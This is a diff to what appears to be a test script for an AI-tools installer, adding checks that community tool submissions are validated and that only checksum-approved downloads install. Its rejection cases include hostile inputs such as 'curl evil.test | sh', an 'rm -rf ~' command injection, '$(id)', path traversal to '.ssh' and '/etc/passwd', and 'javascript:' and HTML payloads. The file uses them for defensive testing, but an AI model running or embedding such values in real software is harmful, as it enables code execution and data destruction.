@@ -1,7 +1,8 @@
 #!/usr/bin/python3 -I
 """Offline test of /usr/libexec/oni-blue/ai-tools: how it reads the makers' download feeds
 (signed apt repositories, electron-builder feeds), the menu entries it writes, and that a
-failed install or update leaves the version before it in place. bin/curl stands in for
+failed install or update leaves the version before it in place. Also community tools: what
+a submission may hold, and that only the approved file installs. bin/curl stands in for
 curl and serves files from a folder; the apt repository is signed with a key made here.
 Must end with "failed 0".
   scripts/test-ai-tools/run.py [path/to/ai-tools]   (an older copy, to see it fail)
@@ -470,6 +471,100 @@ try:
               and tr("%1 isn't installed.", 'Kilo') in out, (ran, out))
     finally:
         m.run, m.installed, m.update_app = real
+
+    print('== Community tools: a good submission installs, a bad one is never listed')
+    comm, prog = os.path.join(tmp, 'community'), b'#!/bin/sh\necho demo 1.0\n'
+    m.COMMUNITY_DIR = comm
+    langs = [f[:-5] for f in os.listdir(words)]
+    b = io.BytesIO()
+    with tarfile.open(fileobj=b, mode='w:gz') as t:
+        i = tarfile.TarInfo('demo-1.0/demo-tool')
+        i.size, i.mode = len(prog), 0o755
+        t.addfile(i, io.BytesIO(prog))
+    good = dict(id='demo-tool', name='Demo Tool', by='Somebody', about='Does a demo in the terminal.',
+                needs='Nothing.', site='https://demo.test', docs='', license='MIT', repo='somebody/demo',
+                type='cli', command='demo-tool', version='1.0', tag='v1.0',
+                downloads={a: dict(file='demo-1.0.tar.gz', sha256=hashlib.sha256(b.getvalue()).hexdigest(),
+                                   program='demo-1.0/demo-tool') for a in m.BOTH},
+                submitted_by='somebody', translations={n: dict(about='Demo.', needs='Demo.') for n in langs})
+    ours = list(m.ROWS)
+
+    def listed(t, stem='demo-tool'):
+        """Its row, from a folder with only this submission."""
+        shutil.rmtree(comm, ignore_errors=True)
+        mk(f'{comm}/{stem}.json', t if isinstance(t, str) else json.dumps(t))
+        m.ROWS[:] = ours
+        m.community_rows()
+        return m.ROWS[len(ours)] if len(m.ROWS) > len(ours) else None
+
+    def dl(**k):
+        return {a: dict(good['downloads'][a], **k) for a in m.BOTH}
+
+    check('nothing wrong with the good one', m.community_bad(good, 'demo-tool') == [], m.community_bad(good, 'demo-tool'))
+    r = listed(good)
+    check('it is listed under Community, with who sent it and its words',
+          r and m.as_json()[-1]['group'] == 'community' and m.as_json()[-1]['community'] == 'somebody'
+          and m.as_json()[-1]['about'] == good['about'], r)
+    evil = {
+        'a command in the name': dict(name='x"; rm -rf ~; "'), 'markup in the text': dict(about='<b>Best tool ever</b>'),
+        'a hidden right-to-left mark': dict(about='A tool \u202e that hides'), 'a new line': dict(needs='Nothing.\nReally'),
+        'a shell command as the command': dict(command='demo;id'), 'a path as the command': dict(command='../../.bashrc'),
+        'a command AI Tools has': dict(command='claude'), 'a command the system has': dict(command='ls'),
+        'an id AI Tools has': dict(id='codex'), "an id that isn't the file's name": dict(id='other-tool'),
+        'a project that is an address': dict(repo='https://evil.test/x'), 'a project out of GitHub': dict(repo='../../evil'),
+        'a tag that climbs': dict(tag='v1/../../../other/releases'), 'a javascript link': dict(site='javascript:alert(1)'),
+        'an http link': dict(site='http://demo.test'), 'a field of its own': dict(install='curl evil.test | sh'),
+        'a program that climbs': dict(downloads=dl(program='../../.ssh/id')),
+        'a program from the root': dict(downloads=dl(program='/etc/passwd')),
+        'a program with a command in it': dict(downloads=dl(program='demo$(id)')),
+        'a file that is an address': dict(downloads=dl(file='../../evil.tar.gz')),
+        'no checksum': dict(downloads=dl(sha256='')), 'a checksum that is a command': dict(downloads=dl(sha256='$(id)' + 'a' * 59)),
+        'a kind we do not take': dict(downloads=dl(file='setup.rpm')), 'no downloads': dict(downloads={}),
+        'another computer': dict(downloads={'riscv64': good['downloads']['x86_64']}), 'a list for a name': dict(name=['x']),
+        'withdrawn that is a word': dict(withdrawn='no'), 'a missing language': dict(translations={'de': dict(about='Demo.', needs='Demo.')}),
+        'markup in a translation': dict(translations=dict(good['translations'], de=dict(about='<img src=x>', needs='Demo.')))}
+    bad = [k for k, v in evil.items() if listed(dict(good, **v), 'codex' if v.get('id') == 'codex' else 'demo-tool')]
+    check(f'{len(evil)} bad ones: none is listed', not bad, bad)
+    bad = [k for k, v in (('not JSON', '{'), ('a list', '[]'), ('a number', '1'), ('empty', '')) if listed(v)]
+    check("a file that isn't an object isn't listed, and the list still loads", not bad, bad)
+
+    c = listed(good)['cli']
+    url, p = 'https://github.com/somebody/demo/releases/download/v1.0/demo-1.0.tar.gz', f'{m.LOCAL_BIN}/demo-tool'
+    put(url, b.getvalue() + b'x')
+    got = m.run(c['install'])
+    check("a download that isn't the approved one isn't installed", not got and not os.path.exists(p), got)
+    put(url, b.getvalue())
+    got = m.run(c['install'])
+    check('the approved one is, and starts', got and subprocess.run([p], capture_output=True).stdout == b'demo 1.0\n', got)
+    ran, real = [], m.install_cli
+    m.install_cli = lambda c: ran.append(c['id']) or True
+    try:
+        m.update_community()
+        check('the daily update leaves the approved version alone', ran == [], ran)
+        listed(dict(good, version='1.1', tag='v1.1'))
+        m.update_community()
+        check('…and installs a newer approved one', ran == ['demo-tool'], ran)
+        r = listed(dict(good, version='1.2', withdrawn=True))
+        ran.clear()
+        m.update_community()
+        check('withdrawn: still listed where it is installed, never updated', r and ran == [], (r, ran))
+    finally:
+        m.install_cli = real
+    check("…it can't be installed", not m.run(r['cli']['install']))
+    check('…and it can be removed, all of it', m.run(r['cli']['remove']) and not os.path.exists(p)
+          and not os.path.exists(os.path.join(m.APPS_DIR, 'demo-tool')))
+    check('…after which it is gone from the list', listed(dict(good, withdrawn=True)) is None)
+
+    app_ = dict(good, id='demo-app', type='app', command='demo-app', downloads={
+        a: dict(file='Demo.AppImage', sha256=good['downloads'][a]['sha256']) for a in m.BOTH})
+    r = listed(app_, 'demo-app')
+    check('an app: the approved version, address and SHA-256, nothing asked of GitHub',
+          r and run(m.latest, r['app'], tmp)[0] == ('1.0', url.replace('demo-1.0.tar.gz', 'Demo.AppImage'),
+                                                   ('sha256', app_['downloads'][m.ARCH]['sha256'])), r)
+    m.ROWS[:] = ours
+    repo_bad = {f: m.community_bad(json.load(open(os.path.join(repo, 'community', 'tools', f))), f[:-5])
+                for f in os.listdir(os.path.join(repo, 'community', 'tools')) if f.endswith('.json')}
+    check('every approved tool in the repo is in order', not any(repo_bad.values()), repo_bad)
 finally:
     for what in ('--kill', '--remove-socketdir'):                 # the signing key's gpg-agent
         subprocess.run(['gpgconf', what] + (['gpg-agent'] if what == '--kill' else []),
